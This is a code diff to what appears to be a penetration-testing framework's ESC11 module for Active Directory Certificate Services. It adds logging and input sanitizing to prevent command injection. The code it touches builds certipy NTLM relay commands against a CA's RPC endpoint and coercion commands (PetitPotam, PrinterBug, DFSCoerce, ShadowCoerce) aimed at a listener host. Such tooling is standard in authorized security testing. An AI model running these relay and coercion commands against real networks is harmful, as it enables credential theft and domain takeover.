@@ -33,6 +33,7 @@ ESC8 but targets the RPC endpoint instead of HTTP web enrollment.
 
 from __future__ import annotations
 
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -52,6 +53,9 @@ from winxploit.core.module_result import (
     ModuleResult,
 )
 from winxploit.modules.ad.adcs.certipy_wrapper import CertipyWrapper
+from winxploit.utils.locale import sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 
 class ESC11Module(BaseModule):
@@ -257,13 +261,18 @@ class ESC11Module(BaseModule):
             )
 
             # Build relay command targeting RPC instead of HTTP
+            s_ca_name = sanitize_command_arg(ca_name)
+            s_template_name = sanitize_command_arg(template_name)
+            s_ca_host = sanitize_command_arg(ca_host)
             relay_cmd = (
-                f"certipy relay -ca {ca_name} "
-                f"-template {template_name} "
-                f"-target 'rpc://{ca_host}'"
+                f"certipy relay -ca {s_ca_name} "
+                f"-template {s_template_name} "
+                f"-target 'rpc://{s_ca_host}'"
             )
             result = await session.execute(relay_cmd)
-            result.stdout if hasattr(result, "stdout") else str(result)
+            relay_stdout = result.stdout if hasattr(result, "stdout") else str(result)
+            if not relay_stdout:
+                logger.debug("Relay server produced no stdout output")
             output_lines.append("[*]   Relay server started")
             output_lines.append("")
 
@@ -357,25 +366,32 @@ class ESC11Module(BaseModule):
         ntlm_hash: str | None,
     ) -> bool:
         """Trigger NTLM authentication coercion from the target."""
+        # Sanitize all user-controlled inputs to prevent command injection
+        s_target = sanitize_command_arg(target)
+        s_listener = sanitize_command_arg(listener)
+        s_domain = sanitize_command_arg(domain)
+        s_username = sanitize_command_arg(username)
+        s_password = sanitize_command_arg(password or "")
+
         if method == "PETITPOTAM":
             cmd = (
-                f"python3 -m petitpotam {listener} {target} "
-                f"-u {username} -p '{password or ''}' -d {domain}"
+                f"python3 -m petitpotam {s_listener} {s_target} "
+                f"-u {s_username} -p '{s_password}' -d {s_domain}"
             )
         elif method == "PRINTERBUG":
             cmd = (
-                f"python3 -m printerbug {domain}/{username}:"
-                f"'{password or ''}'@{target} {listener}"
+                f"python3 -m printerbug {s_domain}/{s_username}:"
+                f"'{s_password}'@{s_target} {s_listener}"
             )
         elif method == "DFSCOERCE":
             cmd = (
-                f"python3 -m dfscoerce -u {username} -p '{password or ''}' "
-                f"-d {domain} {listener} {target}"
+                f"python3 -m dfscoerce -u {s_username} -p '{s_password}' "
+                f"-d {s_domain} {s_listener} {s_target}"
             )
         elif method == "SHADOWCOERCE":
             cmd = (
-                f"python3 -m shadowcoerce -u {username} -p '{password or ''}' "
-                f"-d {domain} {listener} {target}"
+                f"python3 -m shadowcoerce -u {s_username} -p '{s_password}' "
+                f"-d {s_domain} {s_listener} {s_target}"
             )
         else:
             return False
@@ -385,7 +401,8 @@ class ESC11Module(BaseModule):
             stdout = result.stdout if hasattr(result, "stdout") else str(result)
             rc = getattr(result, "return_code", -1)
             return rc == 0 or "success" in stdout.lower()
-        except Exception:
+        except Exception as exc:
+            logger.error("Coercion (%s) failed: %s", method, exc)
             return False
 
     def _build_wrapper(self) -> CertipyWrapper:
